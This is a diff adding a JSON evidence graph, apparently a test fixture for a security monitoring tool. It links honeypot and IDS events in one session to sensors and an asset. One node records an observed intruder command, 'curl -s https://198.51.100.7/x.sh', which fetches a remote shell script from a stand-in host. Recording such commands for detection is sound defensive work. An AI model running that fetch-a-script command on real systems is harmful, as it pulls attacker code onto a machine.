@@ -1,0 +1,189 @@
+{
+  "edges": [
+    {
+      "id": "evt_01JF0000000000000000000001->sensor:blackspider-01:OBSERVED_BY",
+      "method": "structural",
+      "relation": "OBSERVED_BY",
+      "source": "evt_01JF0000000000000000000001",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000001"
+      ],
+      "target": "sensor:blackspider-01"
+    },
+    {
+      "id": "evt_01JF0000000000000000000001->session:blackspider:s-7f3a:BELONGS_TO",
+      "method": "structural",
+      "relation": "BELONGS_TO",
+      "source": "evt_01JF0000000000000000000001",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000001"
+      ],
+      "target": "session:blackspider:s-7f3a"
+    },
+    {
+      "id": "evt_01JF0000000000000000000002->sensor:blackspider-01:OBSERVED_BY",
+      "method": "structural",
+      "relation": "OBSERVED_BY",
+      "source": "evt_01JF0000000000000000000002",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000002"
+      ],
+      "target": "sensor:blackspider-01"
+    },
+    {
+      "id": "evt_01JF0000000000000000000002->session:blackspider:s-7f3a:BELONGS_TO",
+      "method": "structural",
+      "relation": "BELONGS_TO",
+      "source": "evt_01JF0000000000000000000002",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000002"
+      ],
+      "target": "session:blackspider:s-7f3a"
+    },
+    {
+      "id": "evt_01JF0000000000000000000003->sensor:blackspider-01:OBSERVED_BY",
+      "method": "structural",
+      "relation": "OBSERVED_BY",
+      "source": "evt_01JF0000000000000000000003",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000003"
+      ],
+      "target": "sensor:blackspider-01"
+    },
+    {
+      "id": "evt_01JF0000000000000000000003->session:blackspider:s-7f3a:BELONGS_TO",
+      "method": "structural",
+      "relation": "BELONGS_TO",
+      "source": "evt_01JF0000000000000000000003",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000003"
+      ],
+      "target": "session:blackspider:s-7f3a"
+    },
+    {
+      "id": "evt_01JF0000000000000000000004->sensor:suricata-01:OBSERVED_BY",
+      "method": "structural",
+      "relation": "OBSERVED_BY",
+      "source": "evt_01JF0000000000000000000004",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000004"
+      ],
+      "target": "sensor:suricata-01"
+    },
+    {
+      "id": "evt_01JF0000000000000000000005->sensor:blackspider-01:OBSERVED_BY",
+      "method": "structural",
+      "relation": "OBSERVED_BY",
+      "source": "evt_01JF0000000000000000000005",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000005"
+      ],
+      "target": "sensor:blackspider-01"
+    },
+    {
+      "id": "evt_01JF0000000000000000000005->session:blackspider:s-7f3a:PREDICTS",
+      "method": "structural",
+      "relation": "PREDICTS",
+      "source": "evt_01JF0000000000000000000005",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000005"
+      ],
+      "target": "session:blackspider:s-7f3a"
+    },
+    {
+      "confidence": 0.98,
+      "id": "lnk_01JF0000000000000000000001",
+      "method": "same_command",
+      "relation": "CORRELATED_WITH",
+      "source": "evt_01JF0000000000000000000002",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000002",
+        "evt_01JF0000000000000000000003"
+      ],
+      "target": "evt_01JF0000000000000000000003"
+    },
+    {
+      "confidence": 0.5,
+      "id": "lnk_01JF0000000000000000000002",
+      "limitations": "matched on destination address, port and a time window; no source port or flow ID confirms it",
+      "method": "destination_time_window",
+      "relation": "CORRELATED_WITH",
+      "source": "evt_01JF0000000000000000000003",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000003",
+        "evt_01JF0000000000000000000004"
+      ],
+      "target": "evt_01JF0000000000000000000004"
+    },
+    {
+      "id": "session:blackspider:s-7f3a->asset:ast_01JF0000000000000000000001:INTERACTED_WITH",
+      "method": "structural",
+      "relation": "INTERACTED_WITH",
+      "source": "session:blackspider:s-7f3a",
+      "supporting_event_ids": [
+        "evt_01JF0000000000000000000001",
+        "evt_01JF0000000000000000000002",
+        "evt_01JF0000000000000000000003",
+        "evt_01JF0000000000000000000005"
+      ],
+      "target": "asset:ast_01JF0000000000000000000001"
+    }
+  ],
+  "nodes": [
+    {
+      "id": "asset:ast_01JF0000000000000000000001",
+      "kind": "asset",
+      "label": "ast_01JF0000000000000000000001"
+    },
+    {
+      "event_type": "auth_attempt",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000001",
+      "kind": "event",
+      "label": "auth_attempt"
+    },
+    {
+      "event_type": "command_observation",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000002",
+      "kind": "event",
+      "label": "command_observation: curl -s https://198.51.100.7/x.sh"
+    },
+    {
+      "event_type": "network_attempt",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000003",
+      "kind": "event",
+      "label": "network_attempt: 198.51.100.7:443"
+    },
+    {
+      "event_type": "ids_alert",
+      "evidence_type": "observed",
+      "id": "evt_01JF0000000000000000000004",
+      "kind": "event",
+      "label": "ids_alert: PHANTOM lab egress to unapproved destination"
+    },
+    {
+      "event_type": "tactic_prediction",
+      "evidence_type": "predicted",
+      "id": "evt_01JF0000000000000000000005",
+      "kind": "event",
+      "label": "tactic_prediction"
+    },
+    {
+      "id": "sensor:blackspider-01",
+      "kind": "sensor",
+      "label": "blackspider-01 (blackspider)"
+    },
+    {
+      "id": "sensor:suricata-01",
+      "kind": "sensor",
+      "label": "suricata-01 (suricata)"
+    },
+    {
+      "id": "session:blackspider:s-7f3a",
+      "kind": "session",
+      "label": "session s-7f3a"
+    }
+  ]
+}
